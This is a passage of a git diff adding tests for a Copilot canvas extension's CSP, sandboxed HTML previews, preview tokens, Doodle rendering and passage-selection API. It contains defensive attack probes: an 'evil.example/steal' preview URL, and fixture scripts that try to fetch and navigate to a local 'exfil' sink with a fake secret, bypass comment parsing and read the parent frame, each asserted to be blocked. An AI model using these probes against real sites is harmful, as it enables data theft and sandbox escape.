@@ -14,12 +14,22 @@ import {
     buildActiveTarget,
     createNoodleApiClient,
     extractTargetCoordinates,
+    maxSelectedPassageAffixChars,
+    maxSelectedPassageQuoteChars,
     NoodleApiError,
     patchNoodleDoc,
     replaceNoodleDocMarkdown,
     updateNoodleDocTitle,
+    validateSelectedPassage,
+    validateSelectionInput,
 } from "../com.github.copilot/extensions/noodle-doc/noodle-api.mjs";
-import { CanvasAuthToken, canvasTokenHeader, startNoodleCanvasServer } from "../com.github.copilot/extensions/noodle-doc/http-server.mjs";
+import {
+    CanvasAuthToken,
+    canvasTokenHeader,
+    htmlPreviewCsp,
+    startNoodleCanvasServer,
+    viewerDocumentCsp,
+} from "../com.github.copilot/extensions/noodle-doc/http-server.mjs";
 import { renderViewerHtml } from "../com.github.copilot/extensions/noodle-doc/viewer-html.mjs";
 import {
     buildMarkdownPassageEdit,
@@ -42,17 +52,35 @@ import {
     wysiwygToolbarItems,
 } from "../com.github.copilot/extensions/noodle-doc/viewer-editor.mjs";
 import {
+    buildSandboxedHtmlSrcdoc,
+    clampDoodleZoom,
     collectContainerChainForDoc,
+    computeDoodleBounds,
     createPresencePoller,
+    DOODLE_MAX_ZOOM,
+    DOODLE_MIN_ZOOM,
+    extractPassageFromRange,
+    fitDoodleViewport,
+    formatMarkdownBlockquote,
     formatParticipationTooltip,
+    formatSelectionChipLabel,
     groupAgentParticipations,
+    injectPreviewCsp,
+    intersectDoodleShapeOutline,
+    pickShapeLabelFill,
     presencePollIntervalMs,
+    previewCspContent,
+    previewCspMeta,
+    renderDoodleHtml,
+    renderHtmlPageView,
     renderPresencePills,
     renderSectionViewHtml,
     renderSidebarNavHtml,
     renderUpdatesListHtml,
     resolveStarredItems,
+    stepDoodleZoom,
     syncSidebarCollapsedDom,
+    zoomDoodleViewportAt,
 } from "../com.github.copilot/extensions/noodle-doc/viewer-app.mjs";
 
 const noodleUrl = "https://github.com/planning-tracking/noodles/example-org/42";
@@ -3675,6 +3703,1136 @@ test("headless Chromium verifies Starred toggle, Section click vs chevron collap
     assert.equal(conflictEval.result.value.expectedTargetUrl, noodleUrl);
     assert.equal(createdCounter, countBeforeConflict + 1);
 });
+
+test("injectPreviewCsp and renderHtmlPageView preserve <!DOCTYPE html> standards mode, render loopback /api/html-preview src safely without srcdoc, and support Preview/Code modes", () => {
+    assert.equal(viewerDocumentCsp, "frame-src 'self'; object-src 'none'; base-uri 'self';");
+    assert.match(renderViewerHtml(), /<meta http-equiv="Content-Security-Policy" content="frame-src 'self'; object-src 'none'; base-uri 'self';">/);
+
+    for (const csp of [htmlPreviewCsp, previewCspContent]) {
+        assert.match(csp, /default-src 'none'/);
+        assert.match(csp, /script-src 'unsafe-inline'/);
+        assert.match(csp, /style-src 'unsafe-inline'/);
+        assert.match(csp, /img-src data:/);
+        assert.match(csp, /font-src data:/);
+        assert.match(csp, /media-src data:/);
+        assert.match(csp, /connect-src 'none'/);
+        assert.match(csp, /form-action 'none'/);
+        assert.match(csp, /frame-src 'none'/);
+        assert.match(csp, /object-src 'none'/);
+        assert.match(csp, /base-uri 'none'/);
+        assert.match(csp, /sandbox allow-scripts;/);
+    }
+
+    // 1. Controlled <!DOCTYPE html> + CSP <meta> is emitted at byte 0 ahead of every input shape.
+    const fullDoc = [
+        "<!DOCTYPE html>",
+        '<html lang="en" data-theme="dark">',
+        '<head data-note="a>b">',
+        '  <meta charset="utf-8">',
+        "  <style>:root { --accent: #0969da; }</style>",
+        "</head>",
+        "<body>",
+        '  <div id="dash">0</div>',
+        '  <script>document.getElementById("dash").textContent = "42";</script>',
+        "</body>",
+        "</html>",
+    ].join("\n");
+    const injectedFull = injectPreviewCsp(fullDoc);
+    assert.ok(injectedFull.startsWith(`<!DOCTYPE html>${previewCspMeta}<!DOCTYPE html>\n<html lang="en" data-theme="dark">`));
+    assert.match(injectedFull, /<meta charset="utf-8">/);
+    assert.match(injectedFull, /--accent: #0969da/);
+    assert.match(injectedFull, /document\.getElementById\("dash"\)\.textContent = "42"/);
+
+    // 2. HTML fragment without <!DOCTYPE>, <html>, or <head>.
+    const fragment = "<style>.kpi{font-weight:700}</style><div class=\"kpi\">99.9%</div><script>window.__ran = true;</script>";
+    assert.equal(buildSandboxedHtmlSrcdoc(fragment), `<!DOCTYPE html>${previewCspMeta}${fragment}`);
+
+    // 3. renderHtmlPageView uses src="/api/html-preview?..." + sandbox="allow-scripts" (never srcdoc or allow-same-origin).
+    const previewMarkup = renderHtmlPageView({
+        html: "<h1>Metrics</h1><script>1+1</script>",
+        previewUrl: "/api/html-preview?id=doc-1&preview_token=abc123&rev=7",
+        title: "Metrics",
+        viewMode: "preview",
+        frameRev: 3,
+    });
+    assert.match(previewMarkup, /<iframe class="html-preview-frame"[^>]*sandbox="allow-scripts"/);
+    assert.match(previewMarkup, /src="\/api\/html-preview\?id=doc-1&amp;preview_token=abc123&amp;rev=7&amp;_f=3"/);
+    assert.doesNotMatch(previewMarkup, /\bsrcdoc=/);
+    assert.doesNotMatch(previewMarkup, /allow-same-origin/);
+    assert.match(previewMarkup, /data-frame-rev="3"/);
+
+    // Rejects arbitrary external or non-/api/html-preview URLs by falling back to about:blank
+    const unsafePreviewUrlMarkup = renderHtmlPageView({
+        html: "<h1>Metrics</h1>",
+        previewUrl: "https://evil.example/steal",
+        title: "Metrics",
+        viewMode: "preview",
+        frameRev: 1,
+    });
+    assert.match(unsafePreviewUrlMarkup, /src="about:blank"/);
+
+    const codeMarkup = renderHtmlPageView({
+        html: "<h1>Metrics & <script>alert(1)</script></h1>",
+        title: "Metrics",
+        viewMode: "code",
+    });
+    assert.doesNotMatch(codeMarkup, /<iframe/);
+    assert.match(codeMarkup, /class="html-code-view" tabindex="0"/);
+    assert.match(codeMarkup, /&lt;h1&gt;Metrics &amp; &lt;script&gt;alert\(1\)&lt;\/script&gt;&lt;\/h1&gt;/);
+});
+
+test("Doodle viewport math, zoom clamping/stepping, fit-to-view centering, and corkboard shape rendering work accurately", () => {
+    assert.equal(clampDoodleZoom(0.05), DOODLE_MIN_ZOOM);
+    assert.equal(clampDoodleZoom(10), DOODLE_MAX_ZOOM);
+    assert.equal(clampDoodleZoom(1.5), 1.5);
+    assert.equal(clampDoodleZoom(Number.NaN), 1);
+
+    assert.equal(stepDoodleZoom(1, 1), 1.25);
+    assert.equal(stepDoodleZoom(1, -1), 0.75);
+    assert.equal(stepDoodleZoom(DOODLE_MAX_ZOOM, 1), DOODLE_MAX_ZOOM);
+    assert.equal(stepDoodleZoom(DOODLE_MIN_ZOOM, -1), DOODLE_MIN_ZOOM);
+
+    // Cursor-anchored zoom keeps the exact world point beneath the focal point fixed.
+    const initialCam = { zoom: 1, panX: 120, panY: 80 };
+    const focal = { x: 320, y: 230 };
+    const worldBeforeX = (focal.x - initialCam.panX) / initialCam.zoom;
+    const worldBeforeY = (focal.y - initialCam.panY) / initialCam.zoom;
+    const zoomedIn = zoomDoodleViewportAt(initialCam, 2.5, focal);
+    assert.equal(zoomedIn.zoom, 2.5);
+    assert.ok(Math.abs((focal.x - zoomedIn.panX) / zoomedIn.zoom - worldBeforeX) < 1e-9);
+    assert.ok(Math.abs((focal.y - zoomedIn.panY) / zoomedIn.zoom - worldBeforeY) < 1e-9);
+
+    // Small Doodle fits at capped 100% centered; large Doodle scales down to fit within padding.
+    const smallBoard = {
+        shapes: [
+            { id: "s1", kind: "rounded", label: "API", box: { x: 100, y: 50, width: 200, height: 80 } },
+        ],
+        connectors: [],
+    };
+    const smallBounds = computeDoodleBounds(smallBoard);
+    assert.equal(smallBounds.isEmpty, false);
+    const smallFit = fitDoodleViewport(smallBounds, 800, 600, 48);
+    assert.equal(smallFit.zoom, 1);
+    assert.equal(smallFit.panX, 800 / 2 - (100 + 200 / 2) * 1);
+    assert.equal(smallFit.panY, 600 / 2 - (50 + 80 / 2) * 1);
+
+    const largeBounds = { minX: 0, minY: 0, width: 2000, height: 1200, isEmpty: false };
+    const largeFit = fitDoodleViewport(largeBounds, 800, 600, 50);
+    assert.ok(largeFit.zoom < 1 && largeFit.zoom >= DOODLE_MIN_ZOOM);
+    assert.equal(largeFit.zoom, Math.min((800 - 100) / 2000, (600 - 100) / 1200));
+
+    // Point-only and empty drawing shapes do not synthesize a (0, 0) box origin, and minimum bounds expand symmetrically.
+    const pointOnlyBounds = computeDoodleBounds({
+        shapes: [
+            { id: "empty-stroke", kind: "drawing", points: [] },
+            { id: "stroke-1", kind: "drawing", points: [{ x: 1000, y: 800 }, { x: 1120, y: 880 }] },
+        ],
+        connectors: [],
+    });
+    assert.equal(pointOnlyBounds.minX, 1000);
+    assert.equal(pointOnlyBounds.minY, 800);
+
+    const singlePointFit = fitDoodleViewport(
+        computeDoodleBounds({ shapes: [{ id: "pt", kind: "drawing", points: [{ x: 1000, y: 800 }] }], connectors: [] }),
+        800,
+        600,
+    );
+    assert.equal(singlePointFit.zoom, 1);
+    assert.equal(1000 * singlePointFit.zoom + singlePointFit.panX, 400);
+    assert.equal(800 * singlePointFit.zoom + singlePointFit.panY, 300);
+
+    // Connector outline clipping lands on shape perimeter rather than center, and custom fills use WCAG relative contrast.
+    const targetRect = { kind: "rectangle", box: { x: 200, y: 100, width: 100, height: 60 } };
+    assert.deepEqual(intersectDoodleShapeOutline(targetRect, { x: 50, y: 130 }), { x: 200, y: 130 });
+    assert.equal(pickShapeLabelFill("#dbeafe", "rectangle"), "#1f2328");
+    assert.equal(pickShapeLabelFill("#dcfce7", "section"), "#1f2328");
+    assert.equal(pickShapeLabelFill("#00c000", "rounded"), "#1f2328");
+    assert.equal(pickShapeLabelFill("#1e293b", "rectangle"), "#f0f6fc");
+    assert.equal(pickShapeLabelFill("#dbeafe", "actor"), "var(--fg-default)");
+    assert.equal(pickShapeLabelFill("#00000066", "rectangle"), "var(--fg-default)");
+
+    // Empty drawing produces no fallback <rect>, 1-point drawing renders a dot <circle>.
+    const singleAndEmptyDrawingHtml = renderDoodleHtml({
+        shapes: [
+            { id: "d-empty", kind: "drawing", points: [] },
+            { id: "d-dot", kind: "drawing", points: [{ x: 42, y: 84 }] },
+        ],
+        connectors: [],
+    });
+    assert.doesNotMatch(singleAndEmptyDrawingHtml, /data-shape-id="d-empty"/);
+    assert.match(singleAndEmptyDrawingHtml, /<circle class="doodle-shape" data-shape-id="d-dot" cx="42" cy="84"/);
+
+    assert.match(renderDoodleHtml({ shapes: [], connectors: [] }), /class="doodle-viewport is-empty"[\s\S]*This Doodle is empty\./);
+
+    const richDoodleHtml = renderDoodleHtml({
+        shapes: [
+            { id: "r1", kind: "rectangle", label: "Gateway", box: { x: 20, y: 40, width: 120, height: 60 }, fill: "#dbeafe" },
+            { id: "sec", kind: "section", label: "Core", box: { x: 0, y: 0, width: 600, height: 400 }, fill: "#dcfce7" },
+            { id: "e1", kind: "ellipse", label: "Queue", box: { x: 180, y: 40, width: 120, height: 60 } },
+            { id: "d1", kind: "diamond", label: "Valid?", box: { x: 340, y: 40, width: 100, height: 80 } },
+            { id: "db", kind: "database", label: "Postgres", box: { x: 20, y: 160, width: 120, height: 80 } },
+            { id: "ac", kind: "actor", label: "User", box: { x: 200, y: 160, width: 60, height: 80 } },
+            { id: "st", kind: "sticky", label: "Note", box: { x: 320, y: 160, width: 120, height: 80 } },
+            { id: "tx", kind: "text", label: "v2 flow", box: { x: 460, y: 180, width: 100, height: 30 } },
+            { id: "dr", kind: "drawing", points: [{ x: 10, y: 300 }, { x: 80, y: 320 }, { x: 140, y: 290 }] },
+        ],
+        connectors: [
+            { id: "c1", source: { shape_id: "r1" }, target: { shape_id: "e1" }, waypoints: [{ x: 160, y: 20 }], label: "enqueue", line: { dashed: true } },
+        ],
+    });
+    assert.match(richDoodleHtml, /id="doodle-viewport"/);
+    assert.match(richDoodleHtml, /id="doodle-camera"/);
+    // Section paints before connector, and connector paints before non-section shapes.
+    const secIdx = richDoodleHtml.indexOf('data-shape-id="sec"');
+    const connIdx = richDoodleHtml.indexOf('class="doodle-connector"');
+    const r1Idx = richDoodleHtml.indexOf('data-shape-id="r1"');
+    assert.ok(secIdx > -1 && connIdx > secIdx && r1Idx > connIdx, "Expected section -> connector -> shape z-order");
+    assert.match(richDoodleHtml, /data-shape-id="r1"[\s\S]*?fill="#1f2328"[^>]*>Gateway<\/text>/);
+    assert.match(richDoodleHtml, /<ellipse[^>]*cx="240"/);
+    assert.match(richDoodleHtml, /<polygon[^>]*points="/);
+    assert.match(richDoodleHtml, /fill="#dbeafe"/);
+    assert.match(richDoodleHtml, /class="doodle-connector"[^>]*stroke-dasharray="5,4"[^>]*marker-end="url\(#doodle-arrow\)"/);
+    assert.match(richDoodleHtml, /id="doodle-zoom-out"/);
+    assert.match(richDoodleHtml, /id="doodle-zoom-reset"[^>]*>100%<\/button>/);
+    assert.match(richDoodleHtml, /id="doodle-zoom-in"/);
+    assert.match(richDoodleHtml, /id="doodle-zoom-fit"/);
+});
+
+test("selectedPassage extraction, POST /api/select validation, header chip helpers, rehydration, and prompt context injection work end-to-end", async (t) => {
+    const surface = parseHtmlToNodeTree(
+        renderMarkdownToHtml([
+            "## Rollout Plan",
+            "",
+            "First line<br>does not apply: literal",
+            "",
+            "Alpha beta **target selection phrase** omega delta.",
+            "",
+            "- [ ] Task item to skip input",
+        ].join("\n"), { interactiveTasks: true }),
+    );
+    // Find the <strong> text node inside the third block (<p>Alpha beta <strong>target selection phrase</strong> omega delta.</p>)
+    const para = surface.children[2];
+    const strongEl = para.children[0];
+    const strongTextNode = strongEl.childNodes[0];
+
+    const extracted = extractPassageFromRange(surface, {
+        collapsed: false,
+        startContainer: strongTextNode,
+        startOffset: 0,
+        endContainer: strongTextNode,
+        endOffset: strongTextNode.nodeValue.length,
+    });
+    assert.equal(extracted.quote, "target selection phrase");
+    assert.equal(extracted.prefix.length <= 32, true);
+    assert.equal(extracted.suffix.length <= 32, true);
+    assert.match(extracted.prefix, /Alpha beta $/);
+    assert.match(extracted.suffix, /^ omega delta\.\n\nTask item/);
+
+    // Leading/trailing whitespace in raw selection shifts cleanly into prefix/suffix; whitespace-only returns null.
+    const rawWsText = para.childNodes[0]; // "Alpha beta "
+    const shifted = extractPassageFromRange(surface, {
+        collapsed: false,
+        startContainer: rawWsText,
+        startOffset: 5, // " beta "
+        endContainer: rawWsText,
+        endOffset: rawWsText.nodeValue.length,
+    });
+    assert.equal(shifted.quote, "beta");
+    assert.match(shifted.prefix, /Alpha $/);
+    assert.match(shifted.suffix, /^ target selection phrase/);
+
+    assert.equal(extractPassageFromRange(surface, {
+        collapsed: false,
+        startContainer: rawWsText,
+        startOffset: 5,
+        endContainer: rawWsText,
+        endOffset: 6, // " "
+    }), null);
+    assert.equal(extractPassageFromRange(surface, { collapsed: true, startContainer: rawWsText, startOffset: 0, endContainer: rawWsText, endOffset: 0 }), null);
+
+    // Oversized selection flags exceedsLimit and preserves complete fullQuote for Copy Markdown quote.
+    const oversizedSurface = parseHtmlToNodeTree(`<p>${"A".repeat(4050)} after-limit</p>`);
+    const oversizedTextNode = oversizedSurface.children[0].childNodes[0];
+    const oversizedPassage = extractPassageFromRange(oversizedSurface, {
+        collapsed: false,
+        startContainer: oversizedTextNode,
+        startOffset: 0,
+        endContainer: oversizedTextNode,
+        endOffset: 4050,
+    });
+    assert.equal(oversizedPassage.exceedsLimit, true);
+    assert.equal(oversizedPassage.fullQuote.length, 4050);
+    assert.equal(oversizedPassage.quote.length, 4000);
+    assert.equal(oversizedPassage.suffix, " after-limit");
+
+    assert.equal(formatSelectionChipLabel("Short text"), 'Selected: "Short text"');
+    assert.equal(
+        formatSelectionChipLabel("This passage is definitely longer than thirty-two characters in length"),
+        'Selected: "This passage is definitely longe…"',
+    );
+    assert.equal(formatMarkdownBlockquote("Line 1\n\nLine 2"), "> Line 1\n>\n> Line 2");
+
+    // Validation bounds
+    assert.deepEqual(validateSelectedPassage({ quote: "hello", prefix: "pre ", suffix: " suf" }), {
+        quote: "hello",
+        prefix: "pre ",
+        suffix: " suf",
+    });
+    for (const invalidPassage of [
+        "string",
+        [],
+        {},
+        { quote: "   " },
+        { quote: "x".repeat(maxSelectedPassageQuoteChars + 1) },
+        { quote: "ok", prefix: "p".repeat(maxSelectedPassageAffixChars + 1) },
+        { quote: "ok", suffix: "s".repeat(maxSelectedPassageAffixChars + 1) },
+        { quote: "ok", prefix: 123 },
+    ]) {
+        assert.throws(() => validateSelectedPassage(invalidPassage), NoodleApiError);
+    }
+    assert.throws(
+        () => validateSelectionInput({ kind: "decisions", selectedPassage: { quote: "nope" } }),
+        { status: 400 },
+    );
+
+    // End-to-end HTTP POST /api/select + get_source + onUserPromptSubmitted + rehydrateSavedPanels + clear
+    const workspaceDir = await workspace(t);
+    const session = { sessionId: "session-passage", workspacePath: workspaceDir };
+    const docId = "12345678-1234-1234-1234-123456789abc";
+    const fakeApiClient = {
+        fetchNoodleOverview: async () => ({
+            owner: "example-org",
+            number: 42,
+            ownerType: "organization",
+            noodle: {
+                id: "noodle-42",
+                number: 42,
+                title: "Selection Noodle",
+                overview_document_id: docId,
+                html_url: "https://noodles.github.com/example-org/42",
+                owner: { login: "example-org" },
+            },
+            docs: [{ id: docId, title: "Spec Doc", type: "document", position: 0 }],
+            decisions: [],
+            statusUpdates: [],
+            agentParticipations: [],
+            starred_document_ids: [],
+        }),
+        fetchDoc: async () => ({
+            kind: "document",
+            document: { id: docId, title: "Spec Doc", markdown: "Hello world", base_sequence: "1" },
+        }),
+    };
+
+    const app = harness(t, session, { apiClient: fakeApiClient });
+    const opened = await app.open("panel-sel", noodleUrl);
+    const parsedUrl = new URL(opened.url);
+    const origin = parsedUrl.origin;
+    const token = new URLSearchParams(parsedUrl.hash.slice(1)).get("token");
+
+    const passagePayload = {
+        quote: "enforce opaque-origin sandboxing",
+        prefix: "All HTML pages must ",
+        suffix: " while allowing inline scripts.",
+    };
+    const attachRes = await fetch(`${origin}/api/select`, {
+        method: "POST",
+        headers: {
+            [canvasTokenHeader]: token,
+            "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+            kind: "doc",
+            id: docId,
+            pageType: "document",
+            title: "Spec Doc",
+            selectedPassage: passagePayload,
+        }),
+    });
+    assert.equal(attachRes.status, 200);
+
+    const sourceWithPassage = app.source("panel-sel");
+    assert.deepEqual(sourceWithPassage.selectedPassage, passagePayload);
+    assert.deepEqual(sourceWithPassage.activeSelection.selectedPassage, passagePayload);
+    assert.match(sourceWithPassage.observation, /Selected in the panel \(with highlighted passage\)/);
+
+    const promptWithPassage = JSON.parse(app.prompt().additionalContext);
+    assert.deepEqual(promptWithPassage.noodleCanvasTargets[0].selectedPassage, passagePayload);
+    assert.deepEqual(promptWithPassage.noodleCanvasTargets[0].activeSelection.selectedPassage, passagePayload);
+    assert.match(promptWithPassage.observation, /selectedPassage/);
+
+    // Verify rehydration preserves selectedPassage in /api/noodle and prompt context
+    const noodleOverviewJson = await (await fetch(`${origin}/api/noodle`, {
+        headers: { [canvasTokenHeader]: token },
+    })).json();
+    assert.deepEqual(noodleOverviewJson.activeSelection.selectedPassage, passagePayload);
+
+    // Clearing the passage via POST /api/select without selectedPassage removes it cleanly
+    const clearRes = await fetch(`${origin}/api/select`, {
+        method: "POST",
+        headers: {
+            [canvasTokenHeader]: token,
+            "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+            kind: "doc",
+            id: docId,
+            pageType: "document",
+            title: "Spec Doc",
+        }),
+    });
+    assert.equal(clearRes.status, 200);
+    assert.equal(app.source("panel-sel").selectedPassage, undefined);
+    assert.equal(app.source("panel-sel").activeSelection.selectedPassage, undefined);
+    // Stale noodleUrl or same-Noodle stale targetUrl on POST /api/select is rejected with 409 Conflict
+    const staleTargetRes = await fetch(`${origin}/api/select`, {
+        method: "POST",
+        headers: {
+            [canvasTokenHeader]: token,
+            "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+            kind: "doc",
+            id: docId,
+            pageType: "document",
+            title: "Stale Doc",
+            noodleUrl: "https://github.com/planning-tracking/noodles/other-org/99",
+            selectedPassage: passagePayload,
+        }),
+    });
+    assert.equal(staleTargetRes.status, 409);
+
+    const sameNoodleStaleDocUrlRes = await fetch(`${origin}/api/select`, {
+        method: "POST",
+        headers: {
+            [canvasTokenHeader]: token,
+            "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+            kind: "doc",
+            id: docId,
+            pageType: "document",
+            title: "Stale Same-Noodle Target",
+            targetUrl: `${noodleUrl}/documents/99999999-9999-9999-9999-999999999999`,
+            selectedPassage: passagePayload,
+        }),
+    });
+    assert.equal(sameNoodleStaleDocUrlRes.status, 409);
+    assert.equal(app.source("panel-sel").selectedPassage, undefined);
+});
+
+test("GET /api/html-preview enforces isolated previewToken, strict HTTP CSP/sandbox headers, HTML5 doctype, and target-switch cache safety", async (t) => {
+    const htmlDocId = "bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb";
+    const specDocId = "dddddddd-dddd-dddd-dddd-dddddddddddd";
+    let htmlLegacySource = '<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN"><html><body>Legacy</body></html>';
+
+    const server = await startNoodleCanvasServer({
+        initialTarget: resolveDocContext(noodleUrl),
+        apiClient: {
+            fetchNoodleOverview: async () => ({
+                owner: "example-org",
+                number: 42,
+                ownerType: "organization",
+                noodle: { id: "n1", number: 42, title: "T", overview_document_id: null },
+                docs: [],
+                decisions: [],
+                statusUpdates: [],
+                agentParticipations: [],
+                starred_document_ids: [],
+            }),
+            fetchDoc: async (_target, id, pageType) => {
+                if (pageType === "html" || id === htmlDocId) {
+                    return {
+                        kind: "html",
+                        document: { id: htmlDocId, title: "Metrics", html: htmlLegacySource, base_sequence: "4" },
+                    };
+                }
+                return { kind: "document", document: { id, title: "Doc", markdown: "Hi", base_sequence: "1" } };
+            },
+        },
+    });
+    t.after(() => server.close());
+
+    const rootRes = await fetch(`${server.origin}/`);
+    assert.equal(rootRes.status, 200);
+    assert.equal(rootRes.headers.get("content-security-policy"), "frame-src 'self'; object-src 'none'; base-uri 'self';");
+
+    const htmlDocApiRes = await fetch(`${server.origin}/api/doc?id=${htmlDocId}&type=html`, {
+        headers: { [canvasTokenHeader]: server.token },
+    });
+    assert.equal(htmlDocApiRes.status, 200);
+    const htmlDocApiJson = await htmlDocApiRes.json();
+    assert.match(htmlDocApiJson.previewUrl, /^\/api\/html-preview\?id=bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb&preview_token=[0-9a-f]{64}&rev=4$/);
+
+    const extractedPreviewToken = new URL(htmlDocApiJson.previewUrl, server.origin).searchParams.get("preview_token");
+    assert.notEqual(extractedPreviewToken, server.token, "previewToken must be distinct from the Canvas auth token");
+
+    assert.equal((await fetch(`${server.origin}/api/html-preview?id=${htmlDocId}`)).status, 403);
+    assert.equal((await fetch(`${server.origin}/api/html-preview?id=${htmlDocId}&preview_token=${"0".repeat(64)}`)).status, 403);
+    assert.equal((await fetch(`${server.origin}/api/html-preview?id=${htmlDocId}&preview_token=${server.token}`)).status, 403);
+
+    assert.equal((await fetch(`${server.origin}/api/noodle`, {
+        headers: { [canvasTokenHeader]: extractedPreviewToken },
+    })).status, 403);
+    assert.equal((await fetch(`${server.origin}/api/doc?id=${specDocId}&type=document`, {
+        headers: { [canvasTokenHeader]: extractedPreviewToken },
+    })).status, 403);
+    assert.equal((await fetch(`${server.origin}/api/select`, {
+        method: "POST",
+        headers: { [canvasTokenHeader]: extractedPreviewToken, "Content-Type": "application/json" },
+        body: JSON.stringify({ kind: "overview" }),
+    })).status, 403);
+
+    const previewHttpRes = await fetch(`${server.origin}${htmlDocApiJson.previewUrl}`);
+    assert.equal(previewHttpRes.status, 200);
+    assert.equal(previewHttpRes.headers.get("content-type"), "text/html; charset=utf-8");
+    assert.equal(previewHttpRes.headers.get("content-security-policy"), htmlPreviewCsp);
+    assert.equal(previewHttpRes.headers.get("referrer-policy"), "no-referrer");
+    assert.equal(previewHttpRes.headers.get("cache-control"), "no-store");
+    assert.equal(previewHttpRes.headers.get("x-content-type-options"), "nosniff");
+    const previewBodyText = await previewHttpRes.text();
+    assert.ok(previewBodyText.startsWith("<!DOCTYPE html><!DOCTYPE HTML PUBLIC"), "Controlled HTML5 doctype must precede legacy quirks-mode doctypes");
+    assert.doesNotMatch(previewBodyText, new RegExp(server.token));
+});
+
+test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + Preview/Code toggle, Doodle pan/zoom/fit controls, and text-selection-to-chat handoff", async (t) => {
+    const chromeBin = await resolveBrowserBinary();
+    if (!chromeBin || typeof WebSocket !== "function") {
+        t.skip("Chromium binary or WebSocket unavailable");
+        return;
+    }
+
+    const homeDocId = "aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa";
+    const htmlDocId = "bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb";
+    const doodleDocId = "cccccccc-cccc-cccc-cccc-cccccccccccc";
+    const specDocId = "dddddddd-dddd-dddd-dddd-dddddddddddd";
+
+    // Local HTTP sink to verify external navigation/fetch is blocked inside the preview iframe.
+    let exfilNavigationHits = 0;
+    const exfilServer = createHttpServer((_req, res) => {
+        exfilNavigationHits++;
+        res.writeHead(200, { "Content-Type": "text/plain" });
+        res.end("exfil");
+    });
+    await new Promise((resolve, reject) => {
+        exfilServer.once("error", reject);
+        exfilServer.listen(0, "127.0.0.1", resolve);
+    });
+    t.after(() => new Promise((resolve) => exfilServer.close(() => resolve())));
+    const exfilOrigin = `http://127.0.0.1:${exfilServer.address().port}`;
+
+    const interactiveHtmlSource = [
+        `<!--><script>window.__earlyCommentFetch = fetch("${exfilOrigin}/comment-bypass").then(() => true, () => false);</script>-->`,
+        "<!DOCTYPE html>",
+        '<html lang="en" data-theme="dark">',
+        "<head>",
+        '  <meta charset="utf-8">',
+        "  <style>:root { --kpi-color: rgb(9, 105, 218); } body { margin: 0; } #kpi { color: var(--kpi-color); }</style>",
+        "</head>",
+        '<body class="dashboard-body">',
+        '  <h1 id="kpi">Booting</h1>',
+        "  <script>",
+        "    (async () => {",
+        '      const el = document.getElementById("kpi");',
+        '      el.textContent = "Interactive Metrics Ready";',
+        "      const earlyCommentBypassed = await window.__earlyCommentFetch;",
+        "      let parentBlocked = false;",
+        "      try { void window.parent.document.title; } catch { parentBlocked = true; }",
+        "      let fetchBlocked = false;",
+        `      try { await fetch("${exfilOrigin}/blocked"); } catch { fetchBlocked = true; }`,
+        "      const baseURI = String(document.baseURI || '');",
+        "      const baseURIHasNoCanvasHashToken = !baseURI.includes('#token=');",
+        `      try { window.location.href = "${exfilOrigin}/self-nav-leak?secret=1"; } catch {}`,
+        "      window.parent.postMessage({",
+        '        type: "noodle-html-probe",',
+        "        kpiText: el.textContent,",
+        "        kpiColor: getComputedStyle(el).color,",
+        "        compatMode: document.compatMode,",
+        "        htmlTheme: document.documentElement.getAttribute('data-theme'),",
+        "        bodyClass: document.body.className,",
+        "        origin: window.origin,",
+        "        baseURIHasNoCanvasHashToken,",
+        "        earlyCommentBypassed,",
+        "        parentBlocked,",
+        "        fetchBlocked,",
+        '      }, "*");',
+        "    })();",
+        "  </script>",
+        "</body>",
+        "</html>",
+    ].join("\n");
+
+    const targetChangeWaiters = new Set();
+    let server;
+    const waitForServerTarget = (predicate, label = "server target update") => {
+        const current = server?.getEffectiveTarget();
+        if (predicate(current)) return Promise.resolve(current);
+        return new Promise((resolve, reject) => {
+            const timer = setTimeout(() => {
+                targetChangeWaiters.delete(check);
+                reject(new Error(`Timed out waiting for ${label}`));
+            }, 5000);
+            const check = (updated) => {
+                if (predicate(updated)) {
+                    clearTimeout(timer);
+                    targetChangeWaiters.delete(check);
+                    resolve(updated);
+                }
+            };
+            targetChangeWaiters.add(check);
+        });
+    };
+
+    server = await startNoodleCanvasServer({
+        initialTarget: resolveDocContext(noodleUrl),
+        onActiveTargetChanged: (updatedTarget) => {
+            for (const waiter of [...targetChangeWaiters]) {
+                waiter(updatedTarget);
+            }
+        },
+        apiClient: {
+            fetchNoodleOverview: async () => ({
+                owner: "example-org",
+                number: 42,
+                ownerType: "organization",
+                noodle: {
+                    id: "noodle-layer2",
+                    number: 42,
+                    title: "Layer 2 Overview",
+                    overview_document_id: homeDocId,
+                    html_url: "https://noodles.github.com/example-org/42",
+                    owner: { login: "example-org" },
+                },
+                docs: [
+                    { id: htmlDocId, type: "html", title: "Metrics Dashboard", position: 0 },
+                    { id: doodleDocId, type: "doodle", title: "Architecture Doodle", position: 1 },
+                    { id: specDocId, type: "document", title: "Handoff Spec", position: 2 },
+                ],
+                decisions: [{ id: "dec-1", title: "Sandbox Policy", status: "resolved" }],
+                statusUpdates: [],
+                agentParticipations: [],
+                starred_document_ids: [],
+            }),
+            fetchDoc: async (_target, id, pageType) => {
+                if (id === htmlDocId || pageType === "html") {
+                    return {
+                        kind: "html",
+                        document: { id: htmlDocId, title: "Metrics Dashboard", html: interactiveHtmlSource, base_sequence: "4" },
+                    };
+                }
+                if (id === doodleDocId || pageType === "doodle" || pageType === "corkboard") {
+                    return {
+                        kind: "doodle",
+                        document: {
+                            id: doodleDocId,
+                            title: "Architecture Doodle",
+                            shapes: [
+                                { id: "s1", kind: "rounded", label: "Canvas UI", box: { x: 40, y: 60, width: 160, height: 70 } },
+                                { id: "s2", kind: "database", label: "Target Store", box: { x: 300, y: 60, width: 160, height: 80 } },
+                            ],
+                            connectors: [
+                                { id: "c1", source: { shape_id: "s1" }, target: { shape_id: "s2" }, label: "persists" },
+                            ],
+                        },
+                    };
+                }
+                return {
+                    kind: "document",
+                    document: {
+                        id,
+                        title: id === specDocId ? "Handoff Spec" : "Layer 2 Overview",
+                        markdown: [
+                            "## Handoff Architecture",
+                            "",
